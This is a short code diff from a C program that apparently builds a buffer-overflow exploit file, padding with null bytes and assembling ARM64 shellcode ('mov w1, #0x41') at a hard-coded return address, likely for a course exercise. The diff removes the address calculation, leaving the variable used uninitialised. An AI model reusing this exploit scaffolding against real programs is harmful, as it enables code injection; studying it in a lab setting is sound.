@@ -17,9 +17,6 @@ int main(void) {
         putc('\0', psFile);
     }
 
-    shellcode_addr = 0x420058UL + sizeof(name) + padding;
-    printf("%lu\n", shellcode_addr);
-
     /* mov w1, #0x41 ('A') */
     pc_addr = shellcode_addr;
     uiData = MiniAssembler_mov(1, 0x41);
